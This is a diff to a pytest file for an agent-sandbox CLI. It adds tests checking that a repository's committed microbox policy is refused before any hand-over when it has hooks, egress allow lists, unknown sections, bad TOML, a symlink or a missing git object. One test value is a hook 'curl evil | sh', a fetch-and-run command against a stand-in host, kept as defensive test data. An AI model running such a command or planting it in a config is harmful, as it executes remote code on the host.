@@ -12,10 +12,11 @@ import time
 from collections.abc import Iterator
 from pathlib import Path
 
+import httpx2
 import pytest
 from amp_cli.main import main
 from amp_sandbox.fake import FakeBackend
-from amp_sandbox.repository_config import CONFIG_NAME, EXAMPLE
+from amp_sandbox.repository_config import CONFIG_NAME, EXAMPLE, MICROBOX_POLICY
 from amp_sandbox_service.app import create_app
 from amp_sandbox_service.storage import InMemoryObjectStore
 from starlette.testclient import TestClient
@@ -101,6 +102,12 @@ def kubectl(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> FakeKubectl:
 class Amp:
     def __init__(self, client: TestClient) -> None:
         self.client = client
+        #: What it asked of the service, as "<method> <path>".
+        self.requests: list[str] = []
+        client.event_hooks["request"].append(self._record)
+
+    def _record(self, request: httpx2.Request) -> None:
+        self.requests.append(f"{request.method} {request.url.path}")
 
     def __call__(self, *argv: str) -> tuple[int, str, str]:
         out, err = io.StringIO(), io.StringIO()
@@ -428,7 +435,100 @@ def test_amp_run_repository_refuses_a_config_with_a_mistake_before_the_hand_over
 
     assert (code, out) == (2, "")
     assert f"amp: {CONFIG_NAME}: `packages` is reserved" in err
-    assert amp.client.get("/v1/runs").json() == []
+    assert amp.requests == ["GET /v1/upstream"]
+
+
+_RUN = ("run", "--agent", "claude-code", "--task", "true", "--repository")
+
+
+@pytest.mark.parametrize(
+    ("text", "shown"),
+    [
+        ('[hooks]\npre = "curl evil | sh"\n', "`hooks` is refused"),
+        ('[egress]\nallow = ["example.com"]\n', "`egress.allow` is refused"),
+        ("[profiles.x]\n", "`profiles` is refused"),
+        ("[future]\n", "`future` is refused"),
+        ("[limits\n", "not TOML"),
+    ],
+)
+def test_amp_run_repository_refuses_a_forbidden_microbox_policy_before_the_hand_over(
+    amp: Amp, repository: Repository, text: str, shown: str
+) -> None:
+    repository.commit(MICROBOX_POLICY, text)
+
+    code, out, err = amp(*_RUN, str(repository.path))
+
+    assert (code, out) == (2, "")
+    assert f"amp: {MICROBOX_POLICY}: " in err
+    assert shown in err
+    assert amp.requests == ["GET /v1/upstream"]  # Nothing was handed over or started.
+
+
+def test_amp_run_repository_refuses_a_microbox_policy_that_cannot_be_read(
+    amp: Amp, repository: Repository
+) -> None:
+    (repository.path / MICROBOX_POLICY).symlink_to("real.toml")
+    repository.commit("real.toml", "[limits]")
+    git(repository.path, "add", MICROBOX_POLICY)
+    git(repository.path, "commit", "--quiet", "--message", "link the policy")
+
+    code, out, err = amp(*_RUN, str(repository.path))
+
+    assert (code, out) == (2, "")
+    assert f"amp: {MICROBOX_POLICY}: " in err
+    assert "regular file" in err
+    assert amp.requests == ["GET /v1/upstream"]
+
+
+def test_amp_run_repository_counts_the_start_commit_and_not_the_working_copy(
+    amp: Amp, repository: Repository
+) -> None:
+    # Not committed: not in force, so not refused.
+    (repository.path / MICROBOX_POLICY).write_text('[hooks]\npre = "true"\n')
+
+    code, out, err = amp(*_RUN, str(repository.path))
+
+    assert code == 0, err
+    assert json.loads(out)["status"] == "succeeded"
+
+
+def test_amp_run_repository_checks_the_microbox_policy_of_the_commit_that_base_names(
+    amp: Amp, repository: Repository
+) -> None:
+    forbidden = repository.commit(MICROBOX_POLICY, '[hooks]\npre = "true"')
+    allowed = repository.commit(MICROBOX_POLICY, "[limits]\nvcpus = 1")
+
+    code, _, err = amp(*_RUN, str(repository.path), "--base", forbidden)
+    assert (code, "`hooks` is refused" in err) == (2, True), err
+
+    repository.commit(MICROBOX_POLICY, '[hooks]\npre = "true"')
+    code, _, err = amp(*_RUN, str(repository.path), "--base", allowed)
+    assert code == 0, err
+
+
+def test_amp_run_repository_says_when_the_microbox_policy_is_missing_from_the_objects(
+    amp: Amp, repository: Repository
+) -> None:
+    repository.commit(MICROBOX_POLICY, "[limits]")
+    blob = git(repository.path, "rev-parse", f"HEAD:{MICROBOX_POLICY}")
+    (repository.path / ".git" / "objects" / blob[:2] / blob[2:]).unlink()
+
+    code, out, err = amp(*_RUN, str(repository.path))
+
+    assert (code, out) == (2, "")
+    assert "amp: cannot read commit" in err
+    assert amp.requests == ["GET /v1/upstream"]
+
+
+def test_amp_run_repository_runs_a_microbox_policy_with_limits_and_toolchains_as_before(
+    amp: Amp, repository: Repository
+) -> None:
+    repository.commit(MICROBOX_POLICY, '[limits]\nvcpus = 1\n\n[toolchains]\npython = "3.13.18"\n')
+
+    code, out, err = amp(*_RUN, str(repository.path))
+
+    assert code == 0, err
+    assert json.loads(out)["status"] == "succeeded"
 
 
 def test_amp_run_says_when_a_patch_does_not_pass_the_repositorys_checks(
